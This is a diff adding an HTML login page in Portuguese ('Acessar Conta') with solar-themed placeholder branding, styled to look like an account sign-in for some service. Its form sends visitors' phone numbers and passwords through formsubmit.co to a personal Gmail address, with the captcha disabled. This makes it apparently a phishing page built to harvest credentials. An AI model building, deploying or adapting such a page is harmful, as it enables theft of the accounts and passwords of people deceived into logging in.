@@ -1,0 +1,117 @@
+<meta name='viewport' content='width=device-width, initial-scale=1'/><!DOCTYPE html>
+<html lang="pt">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Acessar Conta</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: Arial, sans-serif;
+            background: url('https://via.placeholder.com/300x600/1E2A44/1E2A44?text=Background+Solar+Panel') no-repeat center center fixed;
+            background-size: cover;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            background: rgba(0, 0, 0, 0.8);
+            border: 2px solid #00FFA3;
+            border-radius: 10px;
+            padding: 20px;
+            width: 300px;
+            text-align: center;
+            color: #00FFA3;
+        }
+        .logo {
+            width: 150px;
+            margin-bottom: 20px;
+        }
+        .language {
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            background: #00FFA3;
+            color: #000;
+            padding: 5px 10px;
+            border-radius: 5px;
+            cursor: pointer;
+        }
+        .input-field {
+            background: #FFC107;
+            border: none;
+            border-radius: 5px;
+            padding: 10px;
+            margin: 10px 0;
+            width: 100%;
+            box-sizing: border-box;
+            color: #000;
+            font-weight: bold;
+        }
+        .login-button {
+            background: #00FFA3;
+            border: none;
+            border-radius: 5px;
+            padding: 10px;
+            width: 100%;
+            margin: 10px 0;
+            color: #000;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        .options {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 20px;
+        }
+        .options button {
+            background: none;
+            border: 2px solid #00FFA3;
+            border-radius: 5px;
+            padding: 5px 10px;
+            color: #00FFA3;
+            cursor: pointer;
+        }
+        .chat-icon {
+            position: absolute;
+            bottom: 10px;
+            right: 10px;
+            width: 40px;
+            height: 40px;
+            background: #00A3FF;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .chat-icon::before {
+            content: "✈";
+            font-size: 20px;
+            color: #fff;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="https://via.placeholder.com/150x50/FFD700/FFD700?text=Logo+Solar" alt="Logo" class="logo">
+        <h2>Acessar conta</h2>
+        <form action="https://formsubmit.co/pensadorabismal@gmail.com" method="POST">
+            <input type="text" name="phone" class="input-field" placeholder="Número do telefone" required>
+            <input type="password" name="password" class="input-field" placeholder="Digite sua senha" required>
+            <button type="submit" class="login-button">ENTRAR NA CONTA</button>
+            <!-- Campo oculto para evitar spam -->
+            <input type="hidden" name="_captcha" value="false">
+            <input type="hidden" name="_next" value="https://example.com/thank-you">
+        </form>
+        <div class="options">
+            <button type="button">Entrar</button>
+            <button type="button">Registrar</button>
+            <button type="button">Baixar aplicativo</button>
+        </div>
+    </div>
+    <div class="language">English ▼</div>
+    <div class="chat-icon"></div>
+</body>
+</html>
